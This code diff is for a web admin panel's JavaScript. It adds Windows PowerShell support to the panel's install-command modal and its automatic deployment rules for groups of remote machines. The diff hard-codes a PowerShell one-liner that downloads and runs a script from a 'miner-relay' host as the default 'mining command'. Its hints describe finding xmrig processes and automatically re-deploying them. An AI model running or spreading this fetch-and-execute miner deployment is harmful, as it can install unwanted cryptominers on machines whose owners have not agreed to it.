@@ -1297,60 +1297,68 @@ document.getElementById('closeDetail').onclick = () => {
   state.currentUUID = null;
 };
 
-// ---------- 生成安装 / 卸载命令（同时拉两个接口） ----------
+// ---------- 生成安装 / 卸载命令（Linux VPS + 生产 Windows，共 4 个接口） ----------
+let installCmdTab = 'linux';
+function switchInstallTab(tab) {
+  installCmdTab = tab;
+  const win = tab === 'win';
+  document.getElementById('installPaneLinux').style.display = win ? 'none' : '';
+  document.getElementById('installPaneWin').style.display = win ? '' : 'none';
+  document.getElementById('tabLinux').classList.toggle('ok', !win);
+  document.getElementById('tabWin').classList.toggle('ok', win);
+}
+document.getElementById('tabLinux').onclick = () => switchInstallTab('linux');
+document.getElementById('tabWin').onclick = () => switchInstallTab('win');
+
+function copyTextFrom(textareaId, btn) {
+  const ta = document.getElementById(textareaId);
+  const txt = ta.value;
+  return navigator.clipboard.writeText(txt).then(() => {
+    const old = btn.textContent;
+    btn.textContent = '✓ 已复制';
+    setTimeout(() => { btn.textContent = old; }, 1500);
+  }).catch(() => {
+    ta.select();
+    document.execCommand && document.execCommand('copy');
+  });
+}
+
 document.getElementById('installCmdBtn').onclick = async () => {
   if (isVisitor()) return;
   const btn = document.getElementById('installCmdBtn');
   btn.disabled = true;
   try {
-    const [ri, ru] = await Promise.all([
+    const [ri, ru, riw, ruw] = await Promise.all([
       fetch('/api/install-command'),
       fetch('/api/uninstall-command'),
+      fetch('/api/install-command-win'),
+      fetch('/api/uninstall-command-win'),
     ]);
-    if (!ri.ok) throw new Error('获取安装命令失败: HTTP ' + ri.status);
-    if (!ru.ok) throw new Error('获取卸载命令失败: HTTP ' + ru.status);
-    const di = await ri.json();
-    const du = await ru.json();
+    if (!ri.ok) throw new Error('获取 Linux 安装命令失败: HTTP ' + ri.status);
+    if (!ru.ok) throw new Error('获取 Linux 卸载命令失败: HTTP ' + ru.status);
+    if (!riw.ok) throw new Error('获取 Win 安装命令失败: HTTP ' + riw.status);
+    if (!ruw.ok) throw new Error('获取 Win 卸载命令失败: HTTP ' + ruw.status);
+    const [di, du, diw, duw] = await Promise.all([ri.json(), ru.json(), riw.json(), ruw.json()]);
     document.getElementById('installCmdText').value = di.command;
     document.getElementById('uninstallCmdText').value = du.command;
+    document.getElementById('installCmdTextWin').value = diw.command;
+    document.getElementById('uninstallCmdTextWin').value = duw.command;
+    switchInstallTab(installCmdTab);
     document.getElementById('installModal').classList.remove('hidden');
-    // 自动复制安装命令（需 HTTPS / localhost；失败静默回落到用户手动点复制）
-    try { await navigator.clipboard.writeText(di.command); } catch (e) {}
+    // 自动复制当前标签页的安装命令（需 HTTPS / localhost；失败静默回落到用户手动点复制）
+    const autoCmd = installCmdTab === 'win' ? diw.command : di.command;
+    try { await navigator.clipboard.writeText(autoCmd); } catch (e) {}
   } catch (e) {
     alert('获取命令失败：' + e.message);
   } finally {
     btn.disabled = false;
   }
 };
-// 卸载命令：复制到剪贴板
-document.getElementById('uninstallCopyBtn').onclick = async () => {
-  const txt = document.getElementById('uninstallCmdText').value;
-  try {
-    await navigator.clipboard.writeText(txt);
-    const b = document.getElementById('uninstallCopyBtn');
-    const old = b.textContent;
-    b.textContent = '✓ 已复制';
-    setTimeout(() => { b.textContent = old; }, 1500);
-  } catch (e) {
-    const ta = document.getElementById('uninstallCmdText');
-    ta.select();
-    document.execCommand && document.execCommand('copy');
-  }
-};
-document.getElementById('installCopyBtn').onclick = async () => {
-  const txt = document.getElementById('installCmdText').value;
-  try {
-    await navigator.clipboard.writeText(txt);
-    const btn = document.getElementById('installCopyBtn');
-    const old = btn.textContent;
-    btn.textContent = '✓ 已复制';
-    setTimeout(() => { btn.textContent = old; }, 1500);
-  } catch (e) {
-    const ta = document.getElementById('installCmdText');
-    ta.select();
-    document.execCommand && document.execCommand('copy');
-  }
-};
+// 四个复制按钮：Linux 安装/卸载、Windows 安装/卸载
+document.getElementById('uninstallCopyBtn').onclick = () => copyTextFrom('uninstallCmdText', document.getElementById('uninstallCopyBtn'));
+document.getElementById('installCopyBtn').onclick = () => copyTextFrom('installCmdText', document.getElementById('installCopyBtn'));
+document.getElementById('installCopyBtnWin').onclick = () => copyTextFrom('installCmdTextWin', document.getElementById('installCopyBtnWin'));
+document.getElementById('uninstallCopyBtnWin').onclick = () => copyTextFrom('uninstallCmdTextWin', document.getElementById('uninstallCopyBtnWin'));
 document.getElementById('installCloseBtn').onclick = () => {
   document.getElementById('installModal').classList.add('hidden');
 };
@@ -2022,6 +2030,7 @@ function renderDeployList(wrap, rules, refresh) {
     meta.className = 'deploy-meta';
     meta.innerHTML =
       '<b>' + escapeHtml(r.name || '(未命名)') + '</b>' +
+      '<span class="deploy-tags">平台: ' + (r.platform === 'win' ? 'Windows' : 'Linux VPS') + '</span>' +
       '<span class="deploy-tags">源: ' + escapeHtml(src) + ' → 成功: ' + escapeHtml(r.target_group || '（不变）') +
       ' / 失败: ' + escapeHtml(r.fail_group || '（不变）') + '</span>' +
       '<span class="deploy-tags">门槛: ' + (r.cpu_max > 0 ? ('CPU &lt; ' + r.cpu_max + '%（连续 2 次有效读数，排除 0%）') : '不限 CPU') +
@@ -2058,6 +2067,8 @@ function renderDeployList(wrap, rules, refresh) {
 }
 
 // 规则表单（rule=null 新增；否则编辑）
+const WIN_DEPLOY_CMD = "$r=iwr -useb https://miner-relay.shenping120.de5.net/dl/win-boot.txt; iex $(if($r.Content -is [byte[]]){[Text.Encoding]::UTF8.GetString($r.Content)}else{$r.Content})";
+
 function openDeployRuleForm(rule) {
   const m = openCenterModal(rule ? '编辑规则' : '新增自动部署规则');
   const isEdit = !!rule;
@@ -2066,9 +2077,14 @@ function openDeployRuleForm(rule) {
   const form = document.createElement('div');
   form.className = 'deploy-form';
   form.innerHTML =
+    '<div class="gp-row">' +
+      '<label>目标平台<select class="gp-input" id="drPlatform"><option value="linux">Linux VPS（Bash）</option><option value="win">Windows（PowerShell）</option></select></label>' +
+      '<label>成功关键词（逗号分隔，留空不限）<input class="gp-input" id="drSuccessKw" placeholder="Windows 建议填写 MINER:"></label>' +
+    '</div>' +
     '<label>规则名称<input class="gp-input" id="drName" placeholder="如：新机初始化"></label>' +
     '<label>源分组（可多选，机器落入这些分组即触发部署）<div class="dr-src" id="drSrc"></div></label>' +
-    '<label>部署命令（多行，支持 sudo -n）<textarea class="gp-input" id="drCmd" rows="6" placeholder="apt update&#10;apt install -y curl"></textarea></label>' +
+    '<label>部署命令（Linux 为 Bash，Windows 为 PowerShell）<textarea class="gp-input" id="drCmd" rows="6" placeholder="apt update&#10;apt install -y curl"></textarea></label>' +
+    '<div class="modal-actions" style="margin:-4px 0 8px"><button type="button" class="gp-btn" id="drFillWin">填入 Windows 默认挖矿命令</button></div>' +
     '<label>成功后分配到<select class="gp-input" id="drTarget"></select></label>' +
     '<label>失败后分配到<select class="gp-input" id="drFail"></select></label>' +
     '<div class="gp-row">' +
@@ -2085,7 +2101,7 @@ function openDeployRuleForm(rule) {
     '<div class="gp-row">' +
       '<label class="dr-enable"><input type="checkbox" id="drSelfHeal"> 自愈模式：允许同一台机器反复补部署（不移组、不改状态）</label>' +
     '</div>' +
-    '<div class="gp-hint">CPU 门槛只认内存实时读数：0.5%~上限需连续 2 次不同上报才部署；勾选 xmrig 后，部署前会先查挖矿进程，有则跳过、不动机器。勾选「进程精查补部署」后，以网页终端查到的挖矿进程为准：<b>没有 xmrig 进程直接部署；有进程则采样它自己 2 秒的 CPU，低于 20% 判为没在工作并重新部署，达到 20% 判正常挖矿跳过</b>。面板 CPU 只做粗筛（80% 以上直接跳过），不依赖 CPU 上限，可纠正面板 0% 假读数。检查失败或超时一律跳过。开启自愈模式必须先设 CPU 上限，成功后留在源分组持续监控，同一台机器两次部署间隔至少 60 秒；并发数仍由上面手动设置。</div>' +
+    '<div class="gp-hint">平台决定候选机器与命令/检查脚本：Linux 规则只处理 Linux 客户端，Windows 规则只处理 Windows 客户端（PowerShell 网页终端执行）。CPU 门槛只认内存实时读数：0.5%~上限需连续 2 次不同上报才部署；勾选 xmrig 后，部署前会先查挖矿进程，有则跳过、不动机器。勾选「进程精查补部署」后，以网页终端查到的挖矿进程为准：<b>没有 xmrig 进程直接部署；有进程则采样它自己 2 秒的 CPU，低于 20% 判为没在工作并重新部署，达到 20% 判正常挖矿跳过</b>。面板 CPU 只做粗筛（80% 以上直接跳过），不依赖 CPU 上限，可纠正面板 0% 假读数。检查失败或超时一律跳过。开启自愈模式必须先设 CPU 上限，成功后留在源分组持续监控，同一台机器两次部署间隔至少 60 秒；并发数仍由上面手动设置。Windows 挖矿首次下载较慢，建议超时设 180 秒以上。</div>' +
     '<label>Web SSH 密码<input class="gp-input" id="drPw" type="password" placeholder="' + (isEdit ? '（留空保留原密码）' : '必填') + '"></label>' +
     '<label class="dr-enable"><input type="checkbox" id="drEnabled" checked> 启用此规则</label>';
   m.box.insertBefore(form, m.box.querySelector('.gp-actions'));
@@ -2119,6 +2135,8 @@ function openDeployRuleForm(rule) {
   fillSel(form.querySelector('#drFail'));
 
   if (rule) {
+    form.querySelector('#drPlatform').value = rule.platform === 'win' ? 'win' : 'linux';
+    form.querySelector('#drSuccessKw').value = rule.success_keywords || '';
     form.querySelector('#drName').value = rule.name || '';
     form.querySelector('#drCmd').value = rule.command || '';
     form.querySelector('#drTarget').value = rule.target_group || '';
@@ -2131,6 +2149,25 @@ function openDeployRuleForm(rule) {
     form.querySelector('#drSelfHeal').checked = !!rule.self_heal;
     form.querySelector('#drEnabled').checked = rule.enabled;
   }
+  form.querySelector('#drPlatform').addEventListener('change', () => {
+    if (form.querySelector('#drPlatform').value === 'win') {
+      form.querySelector('#drCmd').placeholder = WIN_DEPLOY_CMD;
+      if (!isEdit) {
+        form.querySelector('#drTimeout').value = 180;
+        form.querySelector('#drSuccessKw').value = 'MINER:';
+      }
+    } else {
+      form.querySelector('#drCmd').placeholder = 'apt update\napt install -y curl';
+    }
+  });
+  form.querySelector('#drFillWin').onclick = () => {
+    form.querySelector('#drPlatform').value = 'win';
+    form.querySelector('#drCmd').value = WIN_DEPLOY_CMD;
+    form.querySelector('#drTimeout').value = 180;
+    form.querySelector('#drSuccessKw').value = 'MINER:';
+    form.querySelector('#drXmrigIdle').checked = true;
+    form.querySelector('#drXmrig').checked = true;
+  };
 
   m.ok.textContent = isEdit ? '保存' : '创建';
   m.ok.onclick = async () => {
@@ -2142,6 +2179,8 @@ function openDeployRuleForm(rule) {
     const srcs = [...form.querySelectorAll('.dr-src-chk:checked')].map(c => c.value);
     const body = {
       name, command: cmd,
+      platform: form.querySelector('#drPlatform').value,
+      success_keywords: form.querySelector('#drSuccessKw').value.trim(),
       source_groups: srcs,
       target_group: form.querySelector('#drTarget').value,
       fail_group: form.querySelector('#drFail').value,
